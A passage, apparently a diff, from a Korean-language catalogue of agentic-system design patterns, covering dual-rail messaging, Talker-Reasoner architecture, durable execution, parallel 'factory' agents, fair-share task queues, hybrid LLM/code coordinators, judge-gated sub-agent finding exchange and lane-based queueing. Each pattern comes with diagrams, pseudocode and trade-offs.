+별도 머신의 에이전트는 동기화 폴더, 큐, 채팅 같은 단일 채널로 협업하며, 이 채널은 결국 조용히 실패함. 죽은 채널과 한가한 채널은 아무것도 오지 않는다는 같은 관찰을 만들고, 예외나 재시도 없이 fleet은 침묵을 동의로 여기며 몇 시간 뒤에야 사람이 발견함. 단일 채널은 sent, delivered, done을 관찰 불가한 하나의 사건으로 합치고, 머신 간 트래픽은 사람에게 보이지 않으며, 죽은 rail에서의 재시도는 침묵만 늘림. 비동기 시스템에서 메시지만으로 충돌한 참여자와 느린 참여자를 구분할 수 없다는 고전적 결과(Chandra & Toueg, 1996)의 실제 모습이며, 두 rail 모두 침묵하면 여전히 timeout과 escalation 필요.
+
+### Solution
+
+모든 메시지를 두 개의 독립 rail로 동시 전송하고, 한 rail만 쓰는 전송 자체를 표현 불가능하게 만듦. Rail A는 동기화 폴더(Syncthing, Dropbox, git)의 file mailbox로 오프라인 동작과 큰 payload를 지원하고, Rail B는 머신과 사람이 함께 읽는 group chat(Telegram, Slack, Discord)으로 동기화 장애에 견디며 트래픽을 사람에게 보여줌. 핵심 장치는 rail 선택 파라미터가 없는 단일 진입점, rail 장애 시 다른 rail로 전달하면서 degradation 알림 발생, rail 간 불일치로 한 polling 주기 안에 장애 위치 특정, 수신자의 ACK <msg-id> 응답과 SLA 초과 시 재확인 후 사람에게 escalation의 네 가지임. 두 rail은 독립적으로 실패해야 하며, 같은 네트워크 경로 뒤의 두 cloud API는 사실상 하나의 rail임. payload는 공통 envelope로 두 rail에 같은 inline-safe 내용이나 같은 opaque reference와 integrity digest를 싣고, 민감 정보는 암호화 envelope나 안전한 capability/reference를 사용하며, 안전한 공통 표현이 없으면 해당 메시지에는 이 패턴 적용 불가.
+
+### When to use
+
+- 별도 머신이나 네트워크의 에이전트가 하나의 채널로 협업하는 경우
+- 침묵이 할 일 없음인지 메시지 유실인지 구분 불가한 경우
+- 사람이 대시보드 없이 fleet 트래픽을 지켜보려는 경우
+
+### Avoid when
+
+- 에이전트가 하나의 프로세스나 하나의 머신을 공유하는 경우
+- 수신자가 중복 제거나 idempotent 처리를 못 하는 경우
+- 두 rail 모두에 안전하게 실을 payload 형태가 없는 경우
+
+### Trade-offs: Pros
+
+- rail 간 불일치 시 단일 rail 장애를 관찰 가능, 단 동시 침묵에는 여전히 timeout과 escalation 필요
+- 성능 저하 상태에서도 전달 유지, 한 rail 장애는 중단이 아닌 경고
+- rail 불일치로 monitoring 주기 안에 실패 경로 특정
+- rail 하나가 사람이 이미 읽는 채팅이라 사람의 가시성을 추가 비용 없이 확보
+
+### Trade-offs: Cons
+
+- 모든 메시지가 중복되며, 중복 제거를 안 하는 수신자는 두 번 실행함. 이 패턴은 idempotency를 요구할 뿐 제공하지 않음
+- 구축하고 유지할 integration이 두 개이며, 각각의 상태를 따로 모니터링해야 함
+- 큰 payload는 접근 제어된 저장소로 외부화하고, 두 rail이 같은 opaque reference와 integrity digest를 실어야 함
+- secret에는 암호화 envelope나 두 rail 모두에 안전한 capability/reference가 필요함. 메시지를 조용히 한 rail로 낮추지 말고, 안전한 공통 envelope가 없으면 다른 전달 설계를 사용
+
+---
+
+## Dual-Speed Realtime Architecture (Talker-Reasoner)
+
+`dual-speed-talker-reasoner-architecture` · [View Original →](https://agentic-patterns.com/patterns/dual-speed-talker-reasoner-architecture/)
+
+> 에이전트를 실시간 대화를 맡는 빠른 Talker와 백그라운드에서 계획과 도구 호출을 맡는 느린 Reasoner로 나누고, 공유 belief state만으로 둘을 연결하는 구조. 깊은 작업이 도는 동안에도 사용자는 바로 응답을 받음.
+
+### Diagrams & Code
+
+```mermaid
+flowchart LR
+    U["User"] -->|"utterance"| T["Talker: fast, one generation per turn"]
+    T -->|"reply at once"| U
+    T -->|"writes dialogue history"| M[("Shared memory")]
+    M -->|"reads the latest committed belief"| T
+    T -->|"starts or joins a run"| R["Reasoner: slow, multi-step, with tools"]
+    R -->|"writes belief, plan, and next action with the turn id"| M
+    T -->|"waits only when the belief marks the turn as plan-dependent"| R
+```
+
+```javascript
+async def on_user_turn(utterance):
+    turn = next_turn_id()
+    memory.current_turn = turn                    # each new utterance moves the turn
+    memory.dialogue.append(utterance)
+    memory.run = start_or_join_run(utterance, turn)    # one run in flight
+
+    belief = memory.belief                             # can lag this utterance
+    if belief.phase_needs_plan and not memory.run.done:
+        belief = await memory.run                      # the wait switch
+    reply = talker(utterance, memory.dialogue, belief)  # one generation
+    memory.dialogue.append(reply)                      # the only history writer
+    return reply
+
+async def reasoner(utterance, turn, cancel):
+    facts, plan = await multi_step_reasoning_and_tools(utterance, cancel)
+    if cancel.is_set or turn is not memory.current_turn:
+        return                                         # the user moved on: discard
+    memory.belief = update(memory.belief, facts, plan)  # the only belief writer
+```
+
+### Problem
+
+사람과 대화하는 에이전트에는 두 가지 일이 있음. 대화의 짧은 공백 안에 답해야 하고, 답을 쓸모 있게 만드는 다단계 추론, 검색, 도구 호출 같은 느린 일도 해야 함. 한 모델이 한 패스에서 둘 다 하면 매 응답이 전체 루프와 각 도구 결과를 기다림. Oracle and Worker 방식은 worker가 oracle 답을 기다리며 멈추고, Multi-Model Orchestration은 단계를 순서대로 실행해서 대화와 깊은 작업이 동시에 돌지 못함.
+
+### Solution
+
+에이전트를 서로 다른 속도로 동시에 도는 두 하위 시스템으로 나누고, 공유 belief state만으로 연결. Talker(System 1)는 실시간 대화를 맡아 턴마다 한 번 생성으로 즉시 답하고, 응답 경로에서 도구를 호출하지 않음. Reasoner(System 2)는 비동기로 다단계 계획, 검색, 도구 호출을 하고 결과를 검증된 사실, 계획, 다음 행동으로 belief에 구조화해 씀. belief는 goal, facts, plan, phase를 담는 JSON이나 XML 타입 레코드이고, Reasoner만 belief를 쓰며 Talker만 대화 기록을 씀. wait switch로 belief가 계획 의존 단계라고 표시할 때만 Talker가 Reasoner를 기다림. 안전 규칙은 두 가지: 턴 id를 붙인 run은 한 번에 하나만 두고 현재 턴일 때만 결과를 commit, Talker는 belief에 있는 내용만 약속.
+
+### When to use
+
+- 에이전트가 대화의 짧은 공백 안에 답해야 하고, 쓸모 있는 답에는 다단계 추론이나 도구 호출이 필요한 경우
+- 한 모델이 같은 패스에서 대화와 계획을 함께 해서, 매 응답이 전체 추론 루프를 기다리는 경우
+- 백그라운드 작업이 진행 중일 때 사용자가 요청을 바꾸거나 취소하는 경우
+- 느린 작업에 대화보다 더 강하거나 더 비싼 모델이 필요한 경우
+
+### Avoid when
+
+- 실시간 사용자가 없는 배치 작업. 강한 모델을 바로 실행
+- 매 응답이 도구 결과에 의존해서 Talker가 매 턴 기다려야 하는 경우
+- 공유 상태를 아직 schema로 정의할 수 없는 경우
+
+### Trade-offs: Pros
+
+- 깊은 작업이 도는 동안에도 사용자가 대화 속도로 응답을 받음
+- 역할마다 필요한 모델을 써서 매 턴 강한 모델 하나를 쓰는 것보다 비용이 적을 수 있음
+- belief state가 검토자가 읽을 수 있는 레코드가 됨
+- 역할을 독립적으로 바꿀 수 있음(다른 모델, 다른 prompt)
+
+### Trade-offs: Cons
+
+- prompt 2개, 모델 2개, schema 1개를 유지해야 함
+- Talker가 오래된 belief를 근거로 답할 수 있음
+- 공유 상태 때문에 단일 루프에는 없는 race가 생김
+- run이 join이나 cancel을 하지 않으면 매 턴 Reasoner run이 루프 하나보다 비용이 큼
+
+---
+
+## Durable Execution & Step Checkpointing
+
+`durable-execution-step-checkpointing` · [View Original →](https://agentic-patterns.com/patterns/durable-execution-step-checkpointing/)
+
+> durable step history를 replay하여 crash, rate limit, 승인 대기로 멈춘 agent run을 마지막 완료 step부터 재개하고, 완료된 LLM 호출이나 커밋된 side effect는 반복하지 않음
+
+### Diagrams & Code
+
+```mermaid
+flowchart LR
+    W["Deterministic workflow code"] -->|"emit command"| H[("Append-only event history")]
+    H -->|"dispatch step"| S["Step worker: LLM call, tool call, token exchange"]
+    S -->|"record result once"| H
+    E["Timer, signal, or approval event"] -->|"wake"| H
+    H -->|"replay recorded results"| W
+    X["Crash, rate limit, or deploy"] -.->|"resume"| W
+```
+
+```javascript
+workflow refund_order(order_id):
+    # Coordinator: no clocks, randomness, or I/O in this function.
+    draft = step("draft-reply", () => call_llm(order_id))
+    wait_for_event("refund-approved", timeout="3 days")
+
+    step("charge-refund",
+         () => charge(order_id, draft.amount, key=f"refund:{order_id}"),
+         compensate=[cancel_refund])
+    step("notify", () => send_email(order_id, draft.body))
+
+step(name, action, compensate=[]):
+    if history.has(name): return history.result(name)   # replay
+    result = run_with_retries(action)                    # may run more than once
+    history.append(name, result, compensate)
+
+on_workflow_failure():
+    for s in reverse(history.completed_steps):
+        if s.compensate: run_with_retries(s.compensate)
+```
+
+### Problem
+
+agent workflow는 LLM 호출, tool 호출, token 교환, 쓰기로 이어진 side effect의 사슬임. worker crash나 redeploy, provider rate limit, 이틀 걸리는 사람의 환불 승인 등으로 run이 중간에 멈출 수 있음. 처음부터 재시작하면 완료된 LLM 호출 비용을 다시 내고 이메일이나 결제를 중복 실행함. 대기 중 프로세스를 유지하면 메모리와 연결을 점유하고 deploy 시 멈추며, 수작업 checkpoint 파일은 workflow마다 복구 코드가 필요하고 side effect와 checkpoint 사이의 crash 시 효과가 반복됨.
+
+### Solution
+
+run을 I/O, 시계, 난수 없이 다음 step만 결정하는 deterministic workflow code와, LLM 추론, tool/API 호출, OAuth token 교환, DB 쓰기 등 외부와 닿는 모든 일을 하는 step(activity)으로 나눔. engine은 step을 실행하고 결과를 append-only event history에 기록함. crash 후 engine은 workflow code를 처음부터 다시 실행하며 기록된 step 결과를 공급하는 replay를 하므로 완료된 step은 다시 실행되지 않음. sleep과 외부 이벤트도 기록되어 workflow가 프로세스 없이 몇 시간에서 며칠간 hibernate 가능함. 안전한 replay를 위해 논리 작업마다 시도 횟수가 아닌 비즈니스 작업(order id + 작업) 기반 idempotency key를 쓰고, 변경 step마다 compensation을 등록해 뒤쪽 실패 시 완료된 쓰기를 역순으로 되돌림(saga 방식, Cloudflare Workflows의 rollback handler).
+
+### When to use
+
+- agent run이 몇 분에서 며칠에 걸치고 sleep, poll, 사람 승인 대기를 포함하는 경우
+- 앞선 step이 이미 커밋된 뒤 한 step이 일시적으로 실패할 수 있는 경우(LLM rate limit, provider timeout, worker deploy)
+- 완료된 step 재실행이 비싸거나 위험한 경우(중복 LLM 호출, 이메일, 결제 등)
+- 뒤쪽 tool의 실패 시 앞선 외부 쓰기를 되돌려야 하는 경우
+
+### Avoid when
+
+- 저렴한 read-only step으로 된 짧은 요청이라 in-process retry loop로 충분한 경우
+- 변경 step을 idempotent하게 만들 수 없어 replay가 side effect를 중복시키는 경우
+- 팀이 deterministic coordinator code와 durable store를 유지할 수 없는 경우
+
+### Trade-offs: Pros
+
+- crash, deploy, rate limit의 비용이 최대 진행 중이던 step 하나로 제한됨
+- 긴 대기 동안 프로세스, 연결, thread를 점유하지 않음
+- 완료된 LLM 호출과 커밋된 쓰기가 반복되지 않음
+- history가 무엇이 언제 어떤 결과로 실행됐는지에 대한 audit trail이 됨
+
+### Trade-offs: Cons
+
+- workflow code가 deterministic해야 하고, 진행 중 run에는 코드 변경을 위한 versioning 전략이 필요함
+- engine이라는 인프라 추가 필요(hosted 또는 self-run 서버, 또는 transactional DB)
+- 기록된 history에 크기 제한이 있어 큰 payload는 다른 곳에 저장해야 함
+- replay로 디버깅이 어려워짐: 같은 코드가 여러 번 실행되고 마지막 실행만 실제 작업을 함
+
+---
+
+## Factory over Assistant
+
+`factory-over-assistant` · [View Original →](https://agentic-patterns.com/patterns/factory-over-assistant/)
+
+> 한 agent를 지켜보는 대신 tests, builds 같은 자동 피드백 루프를 갖춘 여러 자율 agent를 병렬로 띄우고 나중에 확인함.
+
+### Diagrams & Code
+
+```mermaid
+graph TD
+    subgraph Assistant_Old["Assistant Model (Old)"]
+        A1[Human] <-->|Sidebar ping-pong| B1[Agent]
+        B1 -->|One task at a time| C1[Results]
+    end
+
+    subgraph Factory_New["Factory Model (New)"]
+        A2[Human] -->|Spawn tasks| B2[Agent 1]
+        A2 -->|Spawn tasks| B3[Agent 2]
+        A2 -->|Spawn tasks| B4[Agent 3]
+        B2 -->|Automated feedback loops| C2[Results]
+        B3 -->|Automated feedback loops| C3[Results]
+        B4 -->|Automated feedback loops| C4[Results]
+        A2 -->|Check in periodically| C2
+        A2 -->|Check in periodically| C3
+        A2 -->|Check in periodically| C4
+    end
+
+    style B1 fill:#ffcdd2,stroke:#c62828
+    style B2 fill:#c8e6c9,stroke:#2e7d32
+    style B3 fill:#c8e6c9,stroke:#2e7d32
+    style B4 fill:#c8e6c9,stroke:#2e7d32
+```
+
+```yaml
+# Assistant model (old)
+time_distribution:
+  watching_agent_work: 80%
+  actual_development: 20%
+
+# Factory model (new)
+time_distribution:
+  setting_up_automated_loops: 30%
+  spawning_and_orchestrating: 20%
+  review_and_integration: 50%
+```
+
+```javascript
+# Old workflow (assistant)
+user → agent → user → agent → user → agent → result
+
+# New workflow (factory)
+user → spawn(agent1) + spawn(agent2) + spawn(agent3)
+→ do something else
+→ check back later
+→ integrate results
+```
+
+### Problem
+
+sidebar에서 agent와 1:1로 일하며 지켜보고 주고받는 assistant 모델은 생산성과 확장성을 제한한다. 모델이 더 자율적이고 유능해질수록 사람이 피드백 루프로서 병목이 된다. sidebar에서 지켜보면 한 번에 agent 하나만 실행할 수 있다.
+
+### Solution
+
+assistant 모델에서 factory 모델로 전환한다. 여러 자율 agent를 서로 다른 작업에 보내 병렬로 실행한다. 30-60분 뒤에 주기적으로 상태를 확인한다. 사람은 피드백 루프가 되는 대신 tests, builds, skills 같은 자동 피드백 루프를 만드는 데 집중한다. 병렬성과 자율성에 맞춰 최적화하고, 상위 수준의 orchestration과 리뷰를 맡는다. GPT-5.2처럼 45분 이상 자율 작업하는 모델이라면 10개를 띄우고 나중에 한꺼번에 확인할 수 있다.
+
+### When to use
+
+- 모델이 오랫동안 자율적으로 작업할 수 있음
+- tests, builds, linters가 사람 없이 agent 출력을 검증할 수 있음
+- 동시에 실행할 독립 작업이 많음
+
+### Avoid when
+
+- 무엇을 원하는지 아직 모르는 탐색적 작업
+- 작업에 잦은 사람의 지도나 문서화되지 않은 도메인 지식이 필요함
+- 대화형 피드백이 더 빠른 짧은 반복 작업
+
+### Trade-offs: Pros
+
+- 대규모 병렬화: 여러 agent를 동시에 실행
+- 사람 시간의 더 나은 활용: 지켜보기 대신 orchestration에 집중
+- 모델 능력에 따라 확장: 모델이 자율적일수록 factory 효과가 커짐
+- 지연 감소: 각 단계 완료를 기다리지 않음
+- 처리량 증가: 여러 작업을 병렬로 완료
+
+### Trade-offs: Cons
+
+- 통제력 상실: 실시간으로 agent를 조정할 수 없음
+- 피드백 지연: 문제를 30-60분 동안 못 볼 수 있음
+- 준비 부담: 견고한 자동 피드백 루프가 필요함
+- 디버깅이 어려움: 문제가 생기면 과정이 잘 보이지 않음
+- 도구 요구: 좋은 모니터링과 확인 수단이 필요함
+
+---
+
+## Fair-Share Task Queues with Heartbeat Leases
+
+`fair-share-task-queues-with-heartbeat-leases` · [View Original →](https://agentic-patterns.com/patterns/fair-share-task-queues-with-heartbeat-leases/)
+
+> weighted deficit-round-robin 스케줄링으로 공유 agent fleet에 작업을 분배하고, heartbeat lease와 dead-letter 재시도로 죽은 worker에서 복구함.
+
+### Diagrams & Code
+
+```javascript
+dispatch(task):
+    eligible = workers where capabilities ⊇ task.required
+    candidate = argmax(w.deficit - w.in_flight_load for w in eligible)
+    candidate.lease = {task, expires: now() + LEASE_TTL}
+    assign(task, candidate)
+
+heartbeat(worker):          # worker-side, every interval
+    renew(worker.lease)
+
+reconciler():               # dispatcher-side, every RECONCILE_INTERVAL
+    for lease in leases where now() > lease.expires:
+        task = lease.task
+        task.attempts += 1
+        if task.attempts > MAX_RECLAIMS:
+            dead_letter(task)
+        else:
+            dispatch(task)   # reassign to another eligible worker
+```
+
+### Problem
+
+자율 agent fleet이 공유 task queue에서 작업을 가져가면 세 가지 실패가 함께 나타난다. 단순 round-robin은 비용이 아닌 개수로 분배해서 불공정하고, 작업 중 crash한 worker는 task를 영원히 점유하며(lost lease), 반복 실패하는 poison task는 끝없이 재시도된다. Celery, Sidekiq, SQS 같은 기존 시스템은 프로세스용으로 이를 해결하지만, agent 작업은 오래 걸리고 기본적으로 non-idempotent이며 LLM agent의 실패는 깔끔한 예외가 아니라 hang인 경우가 많다.
+
+### Solution
+
+task queue와 agent fleet 사이의 dispatch 계층에 세 가지 메커니즘을 합친다. 첫째, weighted deficit round-robin: 각 worker는 용량 weight에 비례해 매 cycle deficit credit을 쌓고, dispatcher는 deficit이 가장 크고 진행 중 부하가 가장 낮은 worker에 다음 task를 준다. 둘째, dispatch 시점의 capability matching: task의 요구 capability를 모두 가진 worker만 후보로 삼고 그 안에서 deficit 순서를 적용한다. 셋째, heartbeat lease와 dead-lettering: worker는 작업 중 lease를 갱신해야 하고, heartbeat가 멈추면 dispatcher가 task를 회수해 재할당하거나 N번 회수 후 dead-letter로 표시한다. 주기적으로 도는 reconciler loop가 복구를 주기적이고 한정된 방식으로 만들어 스케줄러를 fault-tolerant하게 한다.
+
+### When to use
+
+- 여러 stateless 또는 semi-stateless agent가 하나의 공유 task queue에서 작업을 가져감
+- 작업 비용과 worker 용량이 달라서 단순 round-robin이 일부 worker를 굶기거나 과부하시킴
+- worker가 작업 중 crash 또는 hang하고, 사람 개입 없이 작업을 재할당해야 함
+
+### Avoid when
+
+- agent 하나가 작업을 순차 처리하고 queue가 짧게만 존재함
+- 외부로 꺼낼 수 없는 특정 worker의 로컬 상태에 작업이 묶여 있음
+
+### Trade-offs: Pros
+
+- 개수가 아닌 비용 기준의 공정한 분배
+- 운영자 개입 없이 crash 또는 hang한 worker에서 자동 복구
+- 하나의 스케줄링 규칙이 least-loaded, round-robin, weighted 변형을 모두 포괄함
+
+### Trade-offs: Cons
+
+- 회수 후 task를 재실행할 수 있어야 하며, 진짜 non-idempotent task는 외부 journal이 필요함
+- reconciler가 또 하나의 구성 요소가 되어 자체 모니터링이 필요함
+- heartbeat 트래픽이 fleet 크기에 선형으로 증가함
+
+---
+
+## Hybrid LLM/Code Workflow Coordinator
+
+`hybrid-llm-code-workflow-coordinator` · [View Original →](https://agentic-patterns.com/patterns/hybrid-llm-code-workflow-coordinator/)
+
+> workflow마다 LLM 또는 code script를 coordinator로 고를 수 있게 해서, LLM으로 프로토타입을 만들고 결정성이 중요해지면 리뷰된 code로 옮김.
+
+### Diagrams & Code
+
+```yaml
+# LLM-driven (default, fastest to iterate)
+coordinator: llm
+
+# Code-driven (deterministic, goes through code review)
+coordinator: script
+coordinator_script: scripts/pr_merged.py
+```
+
+```mermaid
+graph LR
+    A[Trigger] --> B{Coordinator Type}
+    B -->|llm| C[LLM Orchestrates]
+    B -->|script| D[Script Orchestrates]
+    C --> E[Tool Calls]
+    D --> E
+    D -.optional.-> F[Subagent LLM]
+    E --> G[Result]
+
+    style C fill:#e3f2fd,stroke:#1976d2,stroke-width:2px
+    style D fill:#e8f5e9,stroke:#388e3c,stroke-width:2px
+```
+
+```python
+# Handler that supports both coordinators
+def execute_workflow(trigger, config):
+    if config.get("coordinator") == "script":
+        # Code-driven: deterministic, goes through review
+        script = config["coordinator_script"]
+        return run_python_script(script, trigger)
+    else:
+        # LLM-driven: flexible, fast iteration
+        prompt = load_prompt(config["prompt"])
+        tools = load_tools(config["tools"])
+        return llm_orchestrate(trigger, prompt, tools)
+```
+
+```python
+# scripts/pr_merged.py
+def handler(trigger, tools, virtual_files, subagent):
+    # Same tools, trigger data, virtual files as LLM
+    messages = tools.slack.get_messages(limit=10)
+
+    pr_urls = extract_pr_urls(messages)
+    statuses = [tools.github.get_status(url) for url in pr_urls]
+
+    for msg, status in zip(messages, statuses):
+        if status in ["merged", "closed"]:
+            tools.slack.add_reacji(msg, "merged")
+
+    # Can use LLM selectively if needed
+    # summary = subagent.summarize(statuses)
+```
+
+### Problem
+
+LLM 기반 workflow는 non-deterministic이라 잘 만든 prompt도 예측 못한 결과를 낼 수 있다. PR 상태에 따라 Slack 메시지에 emoji를 다는 작업처럼 가끔의 오류도 허용 안 되는 경우가 있다. 반면 LLM workflow는 프로토타입이 빠르고 많은 경우에 잘 동작한다. 실험할 때의 유연성과 중요할 때의 결정성이 둘 다 필요하다.
+
+### Solution
+
+설정 가능한 coordinator 파라미터로 LLM 기반과 code 기반 workflow를 모두 지원한다. coordinator: llm이면 handler가 prompt, tools, virtual files를 불러오고 LLM이 호출할 tool을 정한다. coordinator: script이면 custom Python script가 workflow를 제어하며, LLM과 같은 tools, trigger data, virtual files에 접근하고 필요할 때 subagent tool로 LLM을 부를 수 있다. 진행 방식은 1) LLM으로 시작, 2) 실패 관찰, 3) Claude Code로 prompt를 code로 한 번에 재작성, 4) 리뷰를 거쳐 결정적 동작으로 배포 순이다. 이 패턴은 neural 추론(LLM)과 symbolic 계산(code)을 합치면 더 신뢰할 수 있다는 neuro-symbolic AI 원리에 기반한다.
+
+### When to use
+
+- workflow가 빠른 LLM 프로토타입으로 시작함
+- 일부 workflow는 가끔의 LLM 오류도 허용할 수 없음
+- 핵심 workflow 로직은 code review를 거쳐야 함
+
+### Avoid when
+
+- 처음부터 결정적인 작업이라 바로 code를 쓰면 됨
+- 항상 LLM이 필요한 매우 탐색적인 작업
+
+### Trade-offs: Pros
+
+- 두 방식의 장점: 프로토타입 때 LLM의 유연성, 성숙하면 code의 결정성
+- Token 효율: tool별 API 호출 대신 code 실행으로 token을 크게 줄일 수 있음(Anthropic 사례 98.7% 감소, 150,000에서 2,000 tokens, 단 coordinator 선택 자체가 아닌 code 실행에 관한 수치)
+- 쉬운 전환: prompt에서 script로 한 번에 재작성
+- 같은 능력: script도 모든 tool에 접근하고 subagent로 LLM 사용 가능
+- Code review: 핵심 workflow가 표준 리뷰를 거침
+- 점진적 개선: 처음부터 과하게 설계하지 않음
+
+### Trade-offs: Cons
+
+- 두 코드 경로: LLM handler와 script handler를 모두 유지해야 함
+- 재작성 비용: LLM에서 script로 옮기는 시간 투자
+- 덜 동적임: script는 prompt보다 바꾸기 어려움
+
+---
+
+## Judge-Gated Finding Exchange Between Parallel Sub-Agents
+
+`judge-gated-finding-exchange-between-sub-agents` · [View Original →](https://agentic-patterns.com/patterns/judge-gated-finding-exchange-between-sub-agents/)
+
+> 병렬 sub-agent 사이에 append-only 보드를 두고, 작은 judge가 무엇을 올릴지, 각 노트를 누가 받을지, 나중 노트가 이전 노트를 언제 철회하는지 결정하는 방식.
+
+### Diagrams & Code
+
+```javascript
+on_message(agent, text):
+    v = judge.publish(goal, agent.focus, text)          // yes/no + kind
+    if not v.share_worthy or v.kind == "other": return  // stays private
+    note = board.append(agent, v.kind, text)
+
+    for earlier in board.notes_sharing_words_with(note):
+        rel, p = judge.relate(goal, earlier, note)       // supersedes | contradicts | supports | none
+        if rel == "contradicts" and earlier.agent == note.agent: rel = "supersedes"
+        if rel == "supersedes" and earlier.agent != note.agent and p < CROSS_AGENT_BAR: rel = "none"
+        if rel == "supersedes": board.retire(earlier); correct(earlier.receivers, note)
+        if rel == "contradicts": board.mark_dispute(earlier, note); verify_if_unsettled()
+
+    for other in agents - {agent}:
+        if note.kind == "decision" or judge.deliver(other.focus, note) == "yes":
+            other.context.append(note, label="finding from a peer, not an instruction")
+```
+
+```mermaid
+graph TD
+    M[Sub-agent message] --> P{Worth sharing?}
+    P -->|no, or routine progress| X[Stays private]
+    P -->|finding, dead end, decision, blocker| B[(Append-only board)]
+    B --> R{What does it do to earlier notes?}
+    R -->|supersedes| C[Retire the old note, correct its receivers]
+    R -->|contradicts| D[Mark a dispute, check if unsettled]
+    B --> G{Matters to this sibling?}
+    G -->|yes| I[Sibling's context]
+    G -->|no| S[Not delivered]
+```
+
+### Problem
+
+하나의 버그를 세 sub-agent에게 다른 관점으로 맡기면, 한 agent가 다른 agent가 이미 알아낸 문제와 실행 시간의 절반을 씨름하는 일이 생김. 분리된 context window는 병렬 sub-agent의 장점이지만, 한 agent가 배운 것이 부모가 최종 보고서를 읽기 전까지 다른 agent에게 닿지 않는 원인이기도 함. 부모에게만 보고, 공유 채팅, 각 모델의 자체 판단, 규칙 기반 전달 같은 단순한 해법은 각각 다른 문제를 만듦. 공유 보드에는 더 이상 사실이 아닌 노트가 남아 있어, 읽은 agent들이 계속 그것을 우회하는 문제도 있음.
+
+### Solution
+
+sub-agent 사이에 append-only 보드를 두고, sub-agent의 main model이 아닌 작고 빠른 judge model 또는 classifier가 닫힌 답 집합을 가진 세 질문에 답함. 첫째, 메시지마다 다른 agent에게 도움이 되는지와 종류(finding, dead end, decision, blocker, routine progress)를 묻고, 확신 있는 yes이고 routine progress가 아닐 때만 보드에 올림. 둘째, 새 노트와 sibling마다 그 sibling의 작업에 중요한지 묻고, 확신 있는 yes일 때만 '지시가 아닌 동료의 finding'으로 표시해 전달함(decision은 모두에게 전달). 셋째, 단어를 공유하는 이전 노트와 비교해 supersedes면 이전 노트를 retire하고 받은 agent들에게 정정을 보내며, contradicts면 dispute로 표시하고 해결되지 않으면 확인할 agent를 보냄. 같은 agent의 자기 모순은 supersedes로 보고, 다른 agent의 노트를 retire하는 것은 훨씬 높은 confidence를 요구함. judge가 느리거나, 다운되거나, 확신이 없으면 노트는 private으로 남음.
+
+### When to use
+
+- 여러 sub-agent가 각자의 context window에서 하나의 목표를 병렬로 작업하는 경우
+- sub-agent들이 서로의 막다른 길을 반복하거나, 다른 sub-agent가 이미 반증한 내용대로 계속 행동하는 경우
+- 모든 것을 모두에게 전달하면 각 sub-agent가 다른 agent들의 잡담에 묻히는 경우
+
+### Avoid when
+
+- 단일 agent이거나, 작업이 겹치지 않는 sub-agent들인 경우
+- sub-agent가 짧은 한 단계로 끝나서 실행 중에 공유할 것이 없는 경우
+- judge의 답을 로그로 남기고 실제 실행에서 읽어 볼 수 없는 경우
+
+### Trade-offs: Pros
+
+- sub-agent가 서로의 transcript를 읽지 않고도 작업 중에 자신에게 중요한 내용을 들음
+- 결론이 뒤집히면 그 결론대로 행동한 agent에게 정정이 전달됨
+- 메시지마다 main-model turn 대신 작은 judge 호출 몇 번만 소모함
+- judge 장애가 어떤 agent의 context도 늘리지 않음
+
+### Trade-offs: Cons
+
+- judge, 보드, 세 질문 정의를 유지보수해야 함
+- gate의 품질이 judge와 focus 설명의 품질에 달려 있음
+- 누락이 조용히 일어남: publish gate가 버린 finding은 로그를 읽어야만 알 수 있음
+- relation check가 겹치는 노트 수에 따라 늘어나서, 수다스러운 실행에는 상한이 필요함
+- dispute를 누가 해결할지 규칙이 없으면 dispute가 쌓임
+
+---
+
+## Lane-Based Execution Queueing
+
+`lane-based-execution-queueing` · [View Original →](https://agentic-patterns.com/patterns/lane-based-execution-queueing/)
+
+> 작업을 이름 있는 lane으로 보내고, 각 lane에 자체 queue와 동시 실행 한도를 둠. 세션 간 출력이 섞이지 않고 background 작업이 사용자를 막지 않음.
+
+### Diagrams & Code
+
+```typescript
+type LaneState = {
+  queue: QueueEntry[];
+  active: number;           // Currently running tasks
+  maxConcurrent: number;    // Concurrency limit
+  draining: boolean;
+};
+
+const lanes = new Map<string, LaneState>();
+
+function drainLane(lane: string) {
+  const state = getLaneState(lane);
+  // Pump tasks until concurrency limit reached
+  while (state.active < state.maxConcurrent && state.queue.length > 0) {
+    const entry = state.queue.shift();
+    state.active += 1;
+    entry.task().finally(() => {
+      state.active -= 1;
+      pump();  // Drain next entry
+    });
+  }
+}
+
+function enqueueCommandInLane<T>(
+  lane: string,
+  task: () => Promise<T>,
+): Promise<T> {
+  return new Promise((resolve, reject) => {
+    getLaneState(lane).queue.push({ task, resolve, reject });
+    drainLane(lane);
+  });
+}
+```
+
+```typescript
+// Session lane queues a task that itself queues to global lane
+await enqueueCommandInLane(sessionLane, () =>
+  enqueueCommandInLane(globalLane, () =>
+    doBackgroundWork()
+  )
+);
+// Outer promise resolves when inner completes; no circular wait
+```
+
+### Problem
+
+기존 agent 시스템은 모든 작업을 단일 실행 queue로 직렬 처리하여 처리량에 병목이 생김. 동시 실행은 바람직하지만 위험함: 동시 stdin/stdout 쓰기로 출력이 섞이고, 동기화 없는 공유 상태 접근으로 race condition이 생기고, 단순한 동시 queue는 순환 의존으로 deadlock을 만들 수 있음. agent 시스템은 응답성을 위해 병렬성이 필요하지만 격리 보장도 지켜야 함.
+
+### Solution
+
+lane마다 독립 queue와 설정 가능한 동시 실행 한도를 둔 격리된 실행 lane 사용. session lane(예: session:telegram:user123)은 대화별 queue로 메시지 섞임을 막고, global lane(cron, subagent 등)은 session lane을 막지 않고 background 작업을 실행함. lane은 queue chaining으로 계층적으로 중첩 가능(session → global)하며, 바깥 lane이 안쪽 lane을 기다리는 구조로 deadlock을 막음. 각 lane에 maxConcurrent 한도가 있고, 미설정 lane은 기본 1(직렬), main lane은 max(8, available CPU parallelism × 4)가 기본이며 agents.defaults.maxConcurrent로 제한됨. queue에서 너무 오래 기다린 작업은 경고와 callback을 발생시켜 성능 문제를 드러냄.
+
+### When to use
+
+- 여러 사용자 세션이나 채널이 하나의 agent 프로세스를 공유할 때
+- cron이나 sub-agent 같은 background 작업이 사용자 응답을 막으면 안 될 때
+- 동시 실행 명령의 출력이 섞이면 안 될 때
+
+### Avoid when
+
+- 작업에 우선순위, 마감 시간, work stealing이 필요할 때
+- 단일 직렬 queue로도 처리량이 충분할 때
+
+### Trade-offs: Pros
+
+- 격리 보장: lane 간 출력 섞임 없음, 각 lane은 순서 유지
+- 유연한 병렬성: lane별 동시 실행 설정으로 혼합 작업 처리(직렬 UI, 병렬 background)
+- 단순한 사고 모델: 계층적 구성이 구조적 프로그래밍 패턴과 대응
